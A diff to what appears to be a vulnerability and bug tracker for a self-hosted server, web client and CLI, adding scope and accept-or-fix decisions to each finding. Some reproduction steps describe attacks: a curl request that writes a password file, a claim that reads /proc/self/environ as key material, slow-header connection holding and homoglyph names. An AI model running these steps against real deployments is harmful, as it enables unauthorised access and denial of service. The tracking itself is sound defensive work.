+- Relevance: Fix if cheap: an upload across the end of a rotation fails with 503 (the client is told, retries), no stored data lost; take the retiring key row first in RotationManager.end()
 - Where: eds-core/.../managers/RotationManager.java:269-296; UploadDataManager.java:139-207
 - Reproduction: Bob streams a ~20 s first-content upload; 3 s in, alice rotateCircle; at the end PostgreSQL detects a deadlock and the upload is 503, object without content.
 - To close it: Take the retiring key row first in end() (or SKIP LOCKED), or let the upload hold its Trustee row before writing content
@@ -1119,6 +1352,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Medium; CONFIRMED; caused by d106c886
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (58710626: eds_attempts table, NOWAIT delete)
+- Scope: Backend
+- Relevance: Fix if cheap: temporary block of logins by a Member, only with the non-default lock (eds.auth.max.failed.attempts > 0), no data loss; the topic 'Simple source-independent limits on slow bodies and downloads' bounds the slow upload which holds it; the NOWAIT delete of 58710626 closes it
 - Where: ProcessCircleManager.java:358-367; CommonDao.java:453-465, 1060-1086 beginAttempt
 - Reproduction: With max failed attempts > 0, alice deletes a Circle with a slow upload in it; logins for alice from 4 sources hold all passphrase places; everyone else gets 503.
 - To close it: Count attempts outside eds_members or with NOWAIT/lock_timeout; do not wait for content rows while holding the requester's row
@@ -1127,7 +1362,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### DATA4-3: Two administrators who delete each other deadlock; the Stone Administrator's deletion is the one rolled back
 
 - Severity: Low; CONFIRMED; caused by d106c886
-- Status: Open (parked fix). round-4 fix only on iteration/round-2 (58710626)
+- Status: Accepted (small groups: two administrators deleting each other; nothing lost). round-4 fix only on iteration/round-2 (58710626)
+- Scope: Backend
+- Relevance: Accept: needs two administrators deleting each other at once; one is refused, nothing lost
 - Where: eds-core/.../managers/ProcessMemberManager.java:907-932 processDeleteAsAdmin
 - Reproduction: The Stone Administrator deletes opsadmin while opsadmin deletes the Stone Administrator: 40P01 deadlock, the Stone Administrator's request is answered conflict.
 - To close it: Refuse by role before any lock, or take the two Member rows in ID order
@@ -1137,6 +1374,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; SUSPECTED
 - Status: Open (parked fix). code at feature/refactor: refused() returns false at MAX_WATCHED before dropping stale entries
+- Scope: Backend
+- Relevance: Fix if cheap: drop entries older than FORGET_MILLIS before the size check in ClaimWatch.refused
 - Where: eds-core/.../peers/ClaimWatch.java:96-110 refused
 - Reproduction: Hold 1000 distinct claims once, then hold a real job's advisory lock for good: it is neither counted nor logged.
 - To close it: Drop entries older than FORGET_MILLIS before the size check and in overdue()
@@ -1145,26 +1384,20 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### RUNE4-1: Repeating calendar events written by one Member freeze every Member's Rune for tens of seconds after each login, every 30 minutes and after each change
 
 - Severity: Medium; CONFIRMED; caused by independent (missed by 90aad708)
-- Status: Open (parked fix). round-4 fix only on iteration/round-2 (d0b7ecbd, 1eb1433e)
+- Status: Accepted (small groups: hostile Member needed). round-4 fix only on iteration/round-2 (d0b7ecbd, 1eb1433e)
+- Scope: Rune
+- Relevance: Accept: needs a hostile Member writing crafted repeating events
 - Where: webui/src/features/calendar.ts:116-133, 580-621; reminders.ts:56-124
 - Reproduction: bob adds 40 events with DTSTART;TZID year 1000 and RRULE:FREQ=MONTHLY; the admin's tab is unresponsive 39 s after login.
 - To close it: Arithmetic skip-ahead for all rules and COUNT, cached Intl formats, a total step budget per pass, yield between rooms
 - Fix reviewed on iteration/round-2: d0b7ecbd, 057bde81, 1eb1433e, 988b01bf (F4 review: broken as F4-1 day-32 bypass, fixed by 1eb1433e, 988b01bf)
 
-### RUNE4-2: In a chamber, the "passed on and not kept" positions cross the stone as plain JSON, and Rune doesn't say so
-
-- Severity: Medium; CONFIRMED
-- Status: Open (parked fix). round-4 change only on iteration/round-2 (d0b7ecbd: notice only, no encryption)
-- Where: webui/src/features/reporter.ts:76-82; components/location-pane.ts:84-94, 167
-- Reproduction: A chamber Member chooses passing positions; a second socket records the stone relaying SIGNAL location {"lat":..,"lon":..} in plain text.
-- To close it: Seal the signal in a chamber as calls do; until then hide the passing choice or show the notice
-- Owner decision: encrypt chamber positions like call signals? (the owner backlog)
-- Fix reviewed on iteration/round-2: d0b7ecbd, 88b1093b (notice only; F4-7 Tolk notice order fixed by 88b1093b)
-
 ### RUNE4-4: Forgot your passphrase: when the login after a successful recovery fails, Rune shows a raw error and a second press says the code is wrong
 
 - Severity: Info; CONFIRMED; caused by 18daae8e
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (d0b7ecbd)
+- Scope: Rune
+- Relevance: Fix if cheap: keep the recovered state and retry only the login
 - Where: webui/src/account.ts:196-215; components/account-recovery-dialog.ts:47-65
 - Reproduction: Recover with a valid code and drop the following login once: raw error, then "the account recovery code is not right" though the passphrase changed.
 - To close it: After updateMember succeeds keep the recovered state, retry only the login, clear the code
@@ -1174,6 +1407,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; CONFIRMED; caused by 94479ee5
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (2fb76ffa)
+- Scope: Rune
+- Relevance: Fix if cheap: mirror isEmojiPart in name-rules.ts
 - Where: webui/src/e2e/name-rules.ts:27-45; components/plans-pane.ts:73
 - Reproduction: A chamber name with a ZWJ emoji sequence, a keycap or a subdivision flag is shown with U+FFFD; plan guest names pass no rule.
 - To close it: Mirror isEmojiPart (ZWJ, keycap, flag tags); run guest names through shownName
@@ -1183,6 +1418,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; SUSPECTED; caused by 90aad708
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (642dd87c)
+- Scope: Rune
+- Relevance: Fix if cheap: refuse an empty split and shares over 1,000,000 in Tolk (Tolk part)
 - Where: webui/src/features/shapes.ts:37-48; eds-cli/internal/commands/plan.go:112-128, 412-415
 - Reproduction: tolk plan correct <plan> <expense> --split "," (or a share of 2000000), then open the plan in Rune: the expense shows as damaged.
 - To close it: Refuse an empty split and shares over 1,000,000 in Tolk; shared examples in both test suites
@@ -1191,7 +1428,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### RUNE4-7: The location pane reads every track entry of the last day, and a READ Member can add them without limit
 
 - Severity: Low; SUSPECTED
-- Status: Open (parked fix). round-4 change only on iteration/round-2 (057bde81 per-member cap)
+- Status: Accepted (small groups: hostile Member needed). round-4 change only on iteration/round-2 (057bde81 per-member cap)
+- Scope: Rune
+- Relevance: Accept: needs a hostile Member adding tracks without end
 - Where: webui/src/components/location-pane.ts:72-73; features/declarations/location.json
 - Reproduction: A READ Member adds ~50,000 track entries over the socket; every Member opening the location pane downloads and decodes them all.
 - To close it: Fetch tracks only for the opened Member, newest first with a bound; per-Member cap in the declaration
@@ -1202,6 +1441,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; CONFIRMED
 - Status: Open (parked fix). code at feature/refactor: invite-dialog.ts:79 literal "expires after 7 days"
+- Scope: Rune
+- Relevance: Fix if cheap: show the stone's value or no number
 - Where: webui/src/components/invite-dialog.ts:79
 - Reproduction: Set eds.invitation.timeout.hours to 24 and open the invite dialog: it still says 7 days.
 - To close it: Show the stone's value, or no number
@@ -1211,6 +1452,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Medium; CONFIRMED; caused by independent (help text from 9d98cab1)
 - Status: Partly (fa5e8549, aa4c4c1d); rest: TOPIC6-6. topic6 review: texts fixed (made ONCE, SAME file); rest TOPIC6-6: no early server ERROR, MasterKey.java:832 still answers "try again"
+- Scope: Ops
+- Relevance: Accept: left: TOPIC6-6; several stones on one database, operations not yet discussed
 - Where: accessories/podman/stone:601-611 helpMasterKey; MasterKey.java:832 "loads it: try again"
 - Reproduction: Two stones on one database each run generate --next and restart, then north runs masterkey rotate: the other stone answers 591 "try again", then locks.
 - To close it: Help: generate once and copy the file; rotate prints a fingerprint; server logs an ERROR when the NEXT row doesn't match the stone's next source
@@ -1219,7 +1462,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### OPS4-4: stone check reports [OK] for trusted-proxy lists which trust everybody or every process of the host (0.0.0.0/0, ::/0, ::ffff:127.0.0.1, own address)
 
 - Severity: Low; CONFIRMED; caused by ef28b7c4
-- Status: Open (parked fix). round-4 fix only on iteration/round-2 (547a3dba, 217ce0ee)
+- Status: Accepted (small groups: operations, parked). round-4 fix only on iteration/round-2 (547a3dba, 217ce0ee)
+- Scope: Ops
+- Relevance: Accept: stone check of the trusted-proxy list; operations not yet discussed
 - Where: accessories/podman/stone:1179-1204 trustsThisHost; SourceFilter start warning
 - Reproduction: EDS_TRUSTED_PROXIES=0.0.0.0/0 (or the host's LAN address) and stone check: [OK] Trusts the proxies.
 - To close it: Flag ranges containing loopback, prefixes shorter than /8 (v4) or /32 (v6), mapped forms and the host's own addresses
@@ -1228,7 +1473,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### OPS4-5: FitNesse's saveAccount responder writes a password file into eds-testing/ without the login; the lock-down list and eds.sh's check don't cover it
 
 - Severity: Low; CONFIRMED; caused by e96ce24a
-- Status: Open (parked fix). code at feature/refactor: plugins.properties Responders= lists only the five responders, no saveAccount
+- Status: Accepted (small groups: developer tooling only). code at feature/refactor: plugins.properties Responders= lists only the five responders, no saveAccount
+- Scope: Ops
+- Relevance: Accept: FitNesse, developer tooling only
 - Where: eds-testing/plugins.properties:9; eds.sh:1092
 - Reproduction: curl -u eds:whatever -d 'changePassword=1&...' 'http://127.0.0.1:2080/?responder=saveAccount': 303 and eds-testing/passwords.txt written.
 - To close it: Map saveAccount and account to NotFoundResponder, check them in eds.sh, ignore passwords.txt in git
@@ -1237,7 +1484,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### OPS4-7: The scripts strip every blank from an operator-chosen claim code; the stone trims only, so a code with an inner space can't be claimed with masterkey load
 
 - Severity: Info; SUSPECTED
-- Status: Open (parked fix). round-4 fix only on iteration/round-2 (a482c823)
+- Status: Accepted (small groups: operations, parked). round-4 fix only on iteration/round-2 (a482c823)
+- Scope: Ops
+- Relevance: Accept: scripts and an operator-chosen claim code; operations not yet discussed
 - Where: accessories/podman/stone:1685; eds.sh:1247; ClaimCode.java:253
 - Reproduction: EDS_CLAIM_CODE='four random words here 2026' and stone masterkey load on a new stone: 401.
 - To close it: Strip only leading/trailing blanks in the scripts, or ignore blanks in the stone
@@ -1247,6 +1496,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; CONFIRMED; caused by independent (publicKey charset of b4007a18)
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (1aa1271b)
+- Scope: Docs
+- Relevance: Fix if cheap: Base64 the DER key in the RUNNING.md example
 - Where: RUNNING.md:1551-1600; ProcessMemberRequest.java:457
 - Reproduction: Run the walk-through block literally against a test stone: updateMember with a PEM publicKey gets 406, the end prints "Error getting password".
 - To close it: Base64 the DER key in the example and check the return codes
@@ -1256,6 +1507,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; CONFIRMED; caused by 18daae8e
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (1aa1271b)
+- Scope: Docs
+- Relevance: Fix if cheap: update the three texts (the claim banner in ClaimCode.java is Backend)
 - Where: RUNNING.md:446-450, 767; ClaimCode.java:197
 - Reproduction: Read RUNNING.md:446-450 and the claim banner against the running code and podman logs.
 - To close it: Update the three texts
@@ -1264,7 +1517,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### OPS4-10: The image build can't work offline: --no-cache and apk upgrade --no-cache need the Alpine mirrors, and nothing says so
 
 - Severity: Info; CONFIRMED
-- Status: Open (parked fix). round-4 change only on iteration/round-2 (770ae229)
+- Status: Accepted (small groups: build tooling, parked). round-4 change only on iteration/round-2 (770ae229)
+- Scope: Ops
+- Relevance: Accept: offline image build; operations not yet discussed
 - Where: eds.sh:311; accessories/podman/Containerfile:35
 - Reproduction: Build the first Containerfile steps with --pull=newer --no-cache --network=none: apk exits 99 on unavailable repositories.
 - To close it: Document it and offer an --offline build
@@ -1273,7 +1528,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### OPS4-11: The CVE suppressions of .grype.yaml no longer match anything, so they can't be told from live ones
 
 - Severity: Info; CONFIRMED
-- Status: Open (parked fix). round-4 fix only on iteration/round-2 (770ae229)
+- Status: Accepted (small groups: build tooling only). round-4 fix only on iteration/round-2 (770ae229)
+- Scope: Ops
+- Relevance: Accept: CVE scan configuration, tooling only
 - Where: .grype.yaml
 - Reproduction: Syft + Grype on the current image: OpenSSL is 3.5.10-r0, ignoredMatches empty.
 - To close it: Remove them, or fail the scan on unused ignore entries
@@ -1282,7 +1539,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### BLACKBOX4-3: The claim accepts file:///proc/self/environ as the MasterKey source: the key is the stone's environment
 
 - Severity: Low; CONFIRMED; caused by 69da6e0b (miss)
-- Status: Open (parked fix). code at feature/refactor: MasterKeyFileMode has no pseudo file system refusal
+- Status: Accepted (small groups: only the operator with the claim code names the source). code at feature/refactor: MasterKeyFileMode has no pseudo file system refusal
+- Scope: Backend
+- Relevance: Accept: only the claimer with the claim code (the operator) names the source
 - Where: eds-core/.../jce/MasterKeyFileMode.java:61-113; MasterKeyManager claim path
 - Reproduction: On a fresh stone POST /api/v1/masterKey with claimCode and url file:///proc/self/environ: 200 MasterKey unlocked.
 - To close it: Refuse request-named sources on /proc, /sys, /dev (real path, file store type) and KEY=VALUE text
@@ -1293,6 +1552,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by independent (e6666f54)
 - Status: Open (parked fix). code at feature/refactor: CommonDao:221 REFERENCE_VIOLATIONS.contains(state) with Set.of, no null check
+- Scope: Backend
+- Relevance: Fix if cheap: a 500 instead of the busy answer in a rare race, no data loss; check state != null in CommonDao.refusal
 - Where: eds-core/.../model/CommonDao.java:167, 216-226
 - Reproduction: Six workers race moves, copies, deletes, uploads and rotations on the same objects on two stones: one deleteData answers 500 with an NPE at CommonDao.refusal.
 - To close it: Check state != null before the set lookups and let the stale-state failure reach the busy mapping
@@ -1302,6 +1563,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by c03b7113
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (ed39641d, d6e6f09e)
+- Scope: Backend
+- Relevance: Fix if cheap: look-alike Circle names need a hostile Member; apply the single-space rule of account names to every unique name
 - Where: eds-api/.../common/NameRule.java:56, 79, 200
 - Reproduction: With "Project Phoenix" existing, createCircle "Project<NBSP>Phoenix" or "Project  Phoenix": 200 each.
 - To close it: Apply the account-name space rule (single U+0020) to every unique or identity name
@@ -1311,6 +1574,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by 5d3f5cd1
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (ed39641d, d6e6f09e); look-alikes documented as not solved in SECURITY.md:512
+- Scope: Backend
+- Relevance: Owner decision: question: keep the reservation of admin and compare it by skeleton, or drop it? Now: case-folded only; a hostile Member is needed
 - Where: ProcessMemberManager reserved-name check (create, invite, rename)
 - Reproduction: createMember "аdmin" (U+0430) or "ａdmin" (U+FF41): 200; a STANDARD Member invites "аdmin2": 200.
 - To close it: Compare the reserved name (and new names against existing) by the UTS #39 skeleton after NFKC
@@ -1320,7 +1585,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### BLACKBOX4-9: Request headers have no deadline: a trickled header keeps a connection for ever
 
 - Severity: Low; CONFIRMED
-- Status: Open (parked fix). documented limit in SECURITY.md "Slow and idle connections" (header time limit not decided); nginx template at feature/refactor has no client_header_timeout
+- Status: Accepted (small groups: sustained outside attacker, temporary; no header deadline in Vert.x). documented limit in SECURITY.md "Slow and idle connections" (header time limit not decided); nginx template at feature/refactor has no client_header_timeout
+- Scope: Backend
+- Relevance: Accept: needs a sustained outside attacker, temporary; Vert.x has no header deadline; a documented known limit
 - Where: HTTP layer settings (EDS_HTTP_IDLE_TIMEOUT); eds-quarkus/.../BodyReceiver.java
 - Reproduction: Send "GET /api/v1/version HTTP/1.1, Host, X-a: " then one header byte every 2 s: still open after 40 s.
 - To close it: A deadline for the request line and headers (e.g. 10 s) and a cap of connections per source
@@ -1331,6 +1598,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; CONFIRMED; caused by 69da6e0b, 4afcf2c6
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (afe48f34, 78d4315d)
+- Scope: Backend
+- Relevance: Fix if cheap: log texts: say 'taken over, waiting to retire', log client hang-ups at DEBUG
 - Where: MasterKeyManager start messages; CommonService "A request which no endpoint answered failed"
 - Reproduction: Restart a stone with both sources after the take-over but before retirement: it says the replacement is done; close 16 downloads early: 16 ERROR lines.
 - To close it: Tell "taken over, waiting to retire" and "a replacement runs"; log client hang-ups at DEBUG/INFO
@@ -1340,6 +1609,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by 96ff101f
 - Status: Partly (540b6fd9); rest: see details. code at feature/refactor: data.md updateData now lists 'folderId is not a folder' (404) and the feature folder (405); ProcessDataRequest folderId still says 'omit for the Circle's root folder' (wrong for update) and the 405 for a thumbnail/entry is not listed; rest carried by no other id
+- Scope: Backend
+- Relevance: Fix if cheap: contract text of updateData (data.md, ProcessDataRequest, openapi.json)
 - Where: eds-core/.../openapi/operations/data.md:23-37; eds-api/.../requests/ProcessDataRequest.java:123
 - Reproduction: PUT /data/{id} with the folderId of a thumbnail answers 404 'is not a folder', with the .chat folder 405; the contract of updateData listed neither.
 - To close it: data.md: 404 adds 'folderId isn't a folder', 405 adds feature folder and thumbnail/entry; folderId row 'omit to keep the folder'; regenerate openapi.json; neutral folderId schema text
@@ -1348,6 +1619,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; CONFIRMED; caused by 96ff101f
 - Status: Partly (540b6fd9); rest: see details. code at feature/refactor: checkFolder still answers INTEGRITY_WARNING 'No existing Folder could be found.' (409) while add/copy/move answer 404; 540b6fd9 only documents the 409 row (the report's 'document both' option); rest carried by no other id
+- Scope: Backend
+- Relevance: Fix if cheap: one answer for 'not a usable folder' in checkFolder, or document both
 - Where: eds-core/.../managers/ProcessDataManager.java:555-562 (checkFolder) vs :437-441 (findParent)
 - Reproduction: updateData with a random folderId answers 409 'No existing Folder could be found.'; addData under the same id answers 404 'is not a folder'.
 - To close it: let checkFolder answer null and non-folder with findParent's IDENTIFICATION_WARNING, or document both; one answer for 'not a usable folder' across ADD/UPDATE/COPY/MOVE
@@ -1356,6 +1629,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; SUSPECTED
 - Status: Accepted. the owner backlog 'From topic 1': accepted residue, rows moved under a non-folder before the fix stay hidden, no one-off repair (2.0 not live); ConflictFailures still maps 23503 to retry
+- Scope: Backend
+- Relevance: Accept: 2.0 is not live, no old rows to repair
 - Where: eds-core/.../services/ConflictFailures.java:44; no sanity check for rows under a non-folder
 - Reproduction: On a database with a row moved under a non-folder before 96ff101f, deleting that row's parent is answered 503 'try again shortly' for ever.
 - To close it: decide a one-off check/repair before go-live, or record the residue as accepted
@@ -1364,6 +1639,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED
 - Status: Open. code at feature/refactor: client.go http.Client without Transport (DefaultTransport uses ProxyFromEnvironment), ws.go:205 http.ProxyFromEnvironment also for ws://; also listed as a new finding of this phase
+- Scope: Tolk
+- Relevance: Owner decision: question: no proxy for plain-http stones, or leave as documented? Now: the environment's proxy is used
 - Where: eds-cli/internal/client/client.go:66-69; eds-cli/internal/ws/ws.go:202-250
 - Reproduction: With HTTP_PROXY set, tolk login to a stone at http://<LAN address> (--insecure-http): the proxy receives POST .../members/login with the Base64 passphrase; loopback is left out.
 - To close it: no proxy for http:// and ws:// stones (Transport.Proxy nil unless https, same in ws.dial), or at least name the proxy in the plain-http warning and document NO_PROXY
@@ -1373,6 +1650,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by 534ff66c
 - Status: Partly (53e543f0); rest: see details. code at feature/refactor: every curl command is a candidate and needs curl -q --noproxy '*' first (value checked; guide code blocks only); still a fixed FILES list of 4, an assumeTrue skip without eds.sh, and one compliant curl on a joined line hides a second; rest carried by no other id
+- Scope: Ops
+- Relevance: Accept: left: fixed file list and joined curl lines; a test of scripts, tooling only
 - Where: eds-core/src/test/.../ScriptsProxyTest.java:44-64
 - Reproduction: A new script outside the four files with curl to localhost, or "curl -q --noproxy '*' url1; curl -s http://localhost/..." on one line, keeps the test green.
 - To close it: scan all scripts/docs by glob, check each curl invocation on its own, fail instead of skipping in a full checkout
@@ -1381,6 +1660,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by 43783696
 - Status: Accepted. bad81ed0 pins it in MasterKeyRotationTest and PLAN.md records 'Decided: no code for it' (no old-key ciphertext, unreachable, removed at expiry); RUNNING.md/SECURITY.md say so; retire still checks crypto only
+- Scope: Backend
+- Relevance: Accept: decided in PLAN.md: no old-key ciphertext, removed at expiry
 - Where: eds-core/.../model/CommonDao.java:1028 (removeSessionsNotSealedWith); managers/ProcessMemberManager.java:488,496
 - Reproduction: A stone with version 2 loaded and its newer delay passed but not yet switched: a login writes checksum HMAC_v1 and crypto sealed v2; after the retirement the row stays and its token is never found.
 - To close it: version the checksum (or derive the HMAC key from writeVersion) and delete in retire where either is old; at least correct PLAN/SECURITY
@@ -1389,6 +1670,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Medium; CONFIRMED; caused by e42c5585 (kept the older method-agnostic content location and gave it the only 1100m)
 - Status: Partly (6cdf603a); rest: HTTP4-2. code at feature/refactor: nginx content location has limit_except GET PUT, Caddy @upload is method PUT; the location still matches the normalised path, so a slow PUT via %2f/dot-segment forms is passed on unbuffered, and the stone's shared body slots remain: rest is NEW-8 (HTTP4-2)
+- Scope: Backend
+- Relevance: Fix if cheap: left: HTTP4-2, the stone's shared body places (the proxy template part is fixed, Ops); closes with the topic 'Simple source-independent limits on slow bodies and downloads'
 - Where: accessories/podman/stone:681-736 (Caddy @upload, nginx content location); RUNNING.md:1039-1048
 - Reproduction: 33 parallel 1 MiB POSTs at 40 KB/s to /api/v1/data/x/content through the nginx template (EDS_TRUSTED_PROXIES empty), then a login through the proxy: 503 'receiving as many request bodies as it allows'.
 - To close it: unbuffered location for PUT only and by the raw URI (else a buffered @api location), Caddy method PUT; say that an untrusted proxy shares 32 body slots among all clients
@@ -1399,6 +1682,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED (mode 0644) / SUSPECTED (other owner); caused by fa5e8549
 - Status: Partly (aa4c4c1d); rest: NEW-10. code at feature/refactor: help and RUNNING say 'owned by the user of the stone it is given to, with mode 600'; stone check (stone:1188-1193) still tests size and mode only, not the owner: rest is NEW-10
+- Scope: Ops
+- Relevance: Accept: left: NEW-10; operations not yet discussed
 - Where: accessories/podman/stone:604,1339-1340; RUNNING.md:272-274; MasterKeyManager.java:269-281
 - Reproduction: A root-owned 0600 copy (sudo cp) of masterkey.next is unreadable in the keep-id container: the stone logs 'could not be read' and locks at the take-over; stone check sees nothing.
 - To close it: write owner and mode 600 in help and RUNNING; optionally stone check flags a file not owned by $(id -u)
@@ -1406,7 +1691,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### TOPIC6-6: Nothing tells the operator early that a stone has a different next source
 
 - Severity: Info; CONFIRMED
-- Status: Open (parked fix). code at feature/refactor: refreshVersions calls loadWith(row, next) and ignores the result, the status has no next-source value, stone check prints no fingerprint; also listed as a new finding of this phase
+- Status: Accepted (small groups: several stones on one database, operations, parked). code at feature/refactor: refreshVersions calls loadWith(row, next) and ignores the result, the status has no next-source value, stone check prints no fingerprint; also listed as a new finding of this phase
+- Scope: Ops
+- Relevance: Accept: several stones on one database during a MasterKey replacement; operations not yet discussed (the server ERROR in refreshVersions would be Backend)
 - Where: accessories/podman/stone:1175-1181 (stone check); MasterKeyManager.java:365-370 (refreshVersions); StatusManager.java:286-287
 - Reproduction: Give stone B another masterkey.next than A and rotate on A: B logs nothing and answers 'loads it: try again' until it locks itself at the take-over.
 - To close it: fingerprint of masterkey.next in stone check/generate --next to compare; ERROR in refreshVersions when the NEXT row doesn't match; a status value masterKeyNextLoaded
@@ -1416,6 +1703,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED
 - Status: Open. code at feature/refactor: ID_PATTERN_REGEX allows A-F and no external id is lower-cased at the boundary (grep for toLowerCase on ids: none); severity judged here, not by a report
+- Scope: Backend
+- Relevance: Fix if cheap: refuse upper case in ID_PATTERN_REGEX (or lower-case ids at the boundary)
 - Where: eds-api/.../common/Constants.java:73 (ID_PATTERN_REGEX allows A-F)
 - Reproduction: updateData with the folderId of an existing folder written in upper case answers 409 'No existing Folder could be found.'; the same on every operation.
 - To close it: refuse upper case in ID_PATTERN_REGEX, or normalise ids to lower case at the boundary
@@ -1424,6 +1713,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED
 - Status: Open. code at feature/refactor: mv sends UpdateData{FolderID} (or MoveData) and then a separate UpdateData{DataName}; a name check before it narrows but doesn't close the gap; severity judged here, not by a report
+- Scope: Tolk
+- Relevance: Fix if cheap: send one UpdateData with FolderID and DataName
 - Where: eds-cli/internal/commands/files.go:375-398
 - Reproduction: tolk mv room/a.txt room/folder/b.txt while another client creates folder/b.txt: the move succeeds, the rename fails, the file stays moved as a.txt.
 - To close it: in one room send one UpdateData with FolderID and DataName together
@@ -1431,7 +1722,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### NEW-5: The stone script's apiUrl with an IPv6 bind address builds an invalid URL (no brackets)
 
 - Severity: Low; CONFIRMED
-- Status: Open. code at feature/refactor: apiUrl echoes http://$(localAddress):$(port)/api/v1 and localAddress maps only 0.0.0.0 and empty; '::1' gives http://::1:8080 and '::' is not mapped to loopback; read only, severity judged here, not by a report
+- Status: Accepted (small groups: operations, parked). code at feature/refactor: apiUrl echoes http://$(localAddress):$(port)/api/v1 and localAddress maps only 0.0.0.0 and empty; '::1' gives http://::1:8080 and '::' is not mapped to loopback; read only, severity judged here, not by a report
+- Scope: Ops
+- Relevance: Accept: stone script with an IPv6 bind address; operations not yet discussed
 - Where: accessories/podman/stone:150-164 (bindAddress, localAddress, apiUrl)
 - Reproduction: STONE_BIND=::1, then stone masterkey load: curl is given http://::1:8080/api/v1/masterKey, which is not a valid URL.
 - To close it: bracket IPv6 literals in apiUrl, and map '::' to a loopback address in localAddress
@@ -1439,7 +1732,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### NEW-6: An invitation issued behind the flip on a stone that has not switched keeps an old-version HMAC salt: the invitee can't join and the name is blocked for 7 days
 
 - Severity: Low; CONFIRMED
-- Status: Open. code at feature/refactor: retire only deletes Sessions (removeSessionsNotSealedWith); pending invitations are ended at the flip only; severity from the topic 3 review (Low)
+- Status: Accepted (small groups: several stones on one database during a MasterKey replacement; nothing lost). code at feature/refactor: retire only deletes Sessions (removeSessionsNotSealedWith); pending invitations are ended at the flip only; severity from the topic 3 review (Low)
+- Scope: Backend
+- Relevance: Accept: needs several stones on one database during a MasterKey replacement; nothing lost, a new invitation after expiry
 - Where: eds-core/.../managers/ProcessMemberManager.java:329; MasterKeyRotationManager.java:404-420 (retire)
 - Reproduction: After the flip, on a stone still at version 1, invite a new name; after the switch the acceptance answers 'The given invitation is invalid.' and a new invitation is refused until the old one expires.
 - To close it: at the retirement also end pending invitations made behind the flip (version the salt), or repeat the flip's end of invitations
@@ -1448,6 +1743,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; SUSPECTED
 - Status: Open. code at feature/refactor: retire checks stale(current) once in its transaction, nothing refuses or reseals a later old-version write; the topic 3 review found no request path that seals these and commits that late; severity judged here, not by a report
+- Scope: Backend
+- Relevance: Fix if cheap: no request path is known that commits >90 s after the flip; check stale again after the retirement (or refuse a retired version at flush); becomes Blocks if such a path is found
 - Where: MasterKeyRotationManager.java:404-420 (retire); members salt/private_key/recovery_key, trustee/invitation circle_key, row seals
 - Reproduction: A request transaction which sealed a Trustee circle_key with version 1 before its stone switched, and commits after the retirement, leaves a row the stone can't read.
 - To close it: refuse at flush a seal with a retired version, or check stale again after the retirement
@@ -1455,7 +1752,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### NEW-10: stone check does not test the owner of masterkey.next: a copy owned by another user is unreadable in the container and the stone runs without a next source
 
 - Severity: Low; SUSPECTED
-- Status: Open. code at feature/refactor: stone check tests [[ -s ]] and find -perm /077 only, no owner test; severity judged here, not by a report (TOPIC6-3's Low)
+- Status: Accepted (small groups: operations, parked). code at feature/refactor: stone check tests [[ -s ]] and find -perm /077 only, no owner test; severity judged here, not by a report (TOPIC6-3's Low)
+- Scope: Ops
+- Relevance: Accept: stone check of the file owner; operations not yet discussed
 - Where: accessories/podman/stone:1188-1193 (check); eds-core/.../managers/MasterKeyManager.java:269-281
